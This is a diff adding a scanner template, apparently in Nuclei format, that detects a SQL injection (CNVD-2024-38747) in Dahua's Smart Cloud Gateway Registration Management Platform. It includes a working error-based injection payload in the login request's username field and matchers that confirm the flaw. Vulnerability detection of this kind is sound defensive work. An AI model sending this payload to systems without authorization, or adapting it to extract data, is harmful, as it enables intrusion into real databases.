@@ -1,0 +1,36 @@
+id: CNVD-2024-38747
+name: Zhejiang Dahua Smart Cloud Gateway Registration Platform - SQL Injection
+author: s4e-io
+severity: high
+description: Zhejiang Dahua Technology Co., Ltd. Smart Cloud Gateway Registration Management Platform has a SQL injection vulnerability, which can be exploited by attackers to obtain sensitive database information.
+tags:
+- cnvd
+- cnvd2024
+- sqli
+- dahua
+- vuln
+- nuclei
+references:
+- https://blog.csdn.net/qq_39894062/article/details/142982815
+info:
+  imported-from: nuclei
+variables:
+  num: '999999999'
+requests:
+- raw:
+  - 'POST /index.php/User/doLogin HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+
+
+    username=1'')and+updatexml(1,concat(0x7e,md5(999999999),0x7e),1)--+&password='
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - contains_all(body,"md5(999999999)", "XPATH syntax error")
+    - status_code == 404
